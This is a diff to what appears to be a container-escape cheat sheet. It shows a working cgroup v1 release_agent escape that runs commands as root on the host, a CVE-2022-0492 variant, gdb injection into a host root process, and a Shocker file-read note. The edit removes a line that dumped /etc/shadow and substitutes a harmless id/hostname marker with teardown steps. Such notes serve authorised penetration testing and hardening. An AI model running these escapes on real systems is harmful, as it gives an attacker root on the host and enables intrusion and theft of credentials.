@@ -85,15 +85,17 @@ curl -s --unix-socket /run/podman/podman.sock http://d/v4.0.0/libpod/info
 # cgroup v1 (stat -fc %T /sys/fs/cgroup == tmpfs). Host runs release_agent as root on cgroup-empty.
 mkdir /tmp/cgrp && mount -t cgroup -o rdma cgroup /tmp/cgrp && mkdir /tmp/cgrp/x
 echo 1 > /tmp/cgrp/x/notify_on_release
-host_path=$(sed -n 's/.*\bupperdir=\([^,]*\).*/\1/p' /etc/mtab | head -1)   # overlay upperdir on host
+host_path=$(sed -n 's/.*upperdir=\([^,]*\).*/\1/p' /etc/mtab | head -1)   # container root as seen from the host
+orig_agent=$(cat /tmp/cgrp/release_agent)                                # restore later (hierarchy-wide setting)
 echo "$host_path/cmd" > /tmp/cgrp/release_agent
-cat > /cmd <<'EOF'
-#!/bin/sh
-cat /etc/shadow > "$host_path/output" 2>&1 || cat /etc/hostname > /output
-EOF
+# harmless marker; $host_path expands now, so the host writes into our upperdir (= /output here)
+printf '#!/bin/sh\nid > %s/output\nhostname >> %s/output\n' "$host_path" "$host_path" > /cmd
 chmod +x /cmd
 sh -c "echo \$\$ > /tmp/cgrp/x/cgroup.procs"      # enter+exit empties the cgroup -> fires release_agent
-cat /output
+sleep 1; cat /output                               # uid=0(root) + the HOST hostname
+# teardown: restore release_agent, delete /cmd and /output, rmdir x, umount and rmdir /tmp/cgrp
+echo "$orig_agent" > /tmp/cgrp/release_agent
+# Felix Wilhelm (2019-07-17); walkthrough: Trail of Bits, 2019-07-19. Never read /etc/shadow as "proof".
 ```
 
 CVE-2022-0492 variant (unprivileged container, missing cap check): `unshare -UrmC` a new user+mount ns first, then run the same `release_agent` sequence. Only works on kernels before the fix.
@@ -120,7 +122,8 @@ gdb -p <host_root_pid> -batch -ex 'call (int)system("id > /tmp/proof")'
 # or shellcode injection via /proc/<pid>/mem
 
 # CAP_DAC_READ_SEARCH — "Shocker": open_by_handle_at brute-forces host inodes
-# public PoC: read /etc/shadow by guessing the inode file-handle (needs the cap, no mount)
+# public PoC (shocker.c) reads a host file by brute-forcing its inode file handle (needs the cap, no mount);
+#   point it at a harmless marker such as /etc/hostname, never at credential files
 
 # CAP_DAC_OVERRIDE + a writable host-backed file -> edit it regardless of perms
 ```
